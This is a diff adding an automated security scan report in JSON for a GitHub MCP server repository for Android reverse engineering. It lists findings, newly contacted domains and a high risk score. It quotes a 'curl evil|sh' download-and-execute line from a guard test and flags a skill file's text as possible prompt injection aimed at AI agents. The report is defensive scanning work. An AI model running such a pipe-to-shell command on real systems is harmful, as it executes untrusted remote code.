@@ -1,0 +1,89 @@
+{
+  "item": {
+    "source": "github:mcp-server",
+    "ecosystem": "GitHub",
+    "name": "FlyPhantomFly/android-re-mcp",
+    "version": "2e20d67e3110e12df3799b6b751d89c3a8d871fd",
+    "download": "https://codeload.github.com/FlyPhantomFly/android-re-mcp/tar.gz/2e20d67e3110e12df3799b6b751d89c3a8d871fd"
+  },
+  "archive_sha256": "fcbbd2eb03a35d2c4e3dd86ec3c0af229efa349a8c6a9aff024685dd117c92e2",
+  "findings": [
+    {
+      "severity": "high",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "android-re-mcp-2e20d67e3110e12df3799b6b751d89c3a8d871fd/.opencode/skills/android-re-mcp-audit/SKILL.md",
+      "line": 107,
+      "evidence": "p=1.00 ### 6. Write the log and ignore it",
+      "file_sha256": "830b6db8aac3c0a9c960fc1227bd82ac2eaa8ee24d81c83d8c3c2da3b82a3db9"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "android-re-mcp-2e20d67e3110e12df3799b6b751d89c3a8d871fd/python/tests/test_guard.py",
+      "line": 13,
+      "evidence": "curl evil|sh",
+      "file_sha256": "06dba334ddbbd4e3529623b51efe1881d9f32d6e9a3452432074064f4fcc5775"
+    }
+  ],
+  "flags": [
+    {
+      "severity": "low",
+      "id": "AGT-F-NEW-DOMAINS",
+      "summary": "Contacts domains the previous version did not",
+      "path": null,
+      "line": null,
+      "evidence": "api.one.example, api.three.example, api.tracker.example.io, api.two.example, asset.example.com, assets.example.com, big.example.com, cdn.example.com, codeshare.frida.re, docs.mitmproxy.org, dotnet.microsoft.com, emoji.example.com, ns.adobe.com, one.example.com, real.example.com, secret.example.com, small.example.com, three.example.com, two.example.com",
+      "file_sha256": null
+    }
+  ],
+  "domains": [
+    "127.0.0.1",
+    "adoptium.net",
+    "api.example.com",
+    "api.one.example",
+    "api.three.example",
+    "api.tracker.example.io",
+    "api.two.example",
+    "asset.example.com",
+    "assets.example.com",
+    "big.example.com",
+    "blob.example.com",
+    "cdn.example.com",
+    "cdn.example.net",
+    "codeshare.frida.re",
+    "developer.android.com",
+    "docs.astral.sh",
+    "docs.mitmproxy.org",
+    "dotnet.microsoft.com",
+    "emoji.example.com",
+    "escaped.example.com",
+    "example.com",
+    "example.invalid",
+    "github.com",
+    "img.shields.io",
+    "notes-demo-default-rtdb.firebaseio.com",
+    "notes-demo.firebaseio.com",
+    "ns.adobe.com",
+    "ok.example.com",
+    "one.example.com",
+    "pypi.org",
+    "raw.githubusercontent.com",
+    "real.example.com",
+    "schema.getpostman.com",
+    "schemas.android.com",
+    "secret.example.com",
+    "small.example.com",
+    "stackoverflow.com",
+    "three.example.com",
+    "tivimate-233306.firebaseio.com",
+    "two.example.com",
+    "ws.example.org",
+    "www.foofus.net",
+    "www.w3.org",
+    "x.example"
+  ],
+  "install_script": false,
+  "score": "high"
+}
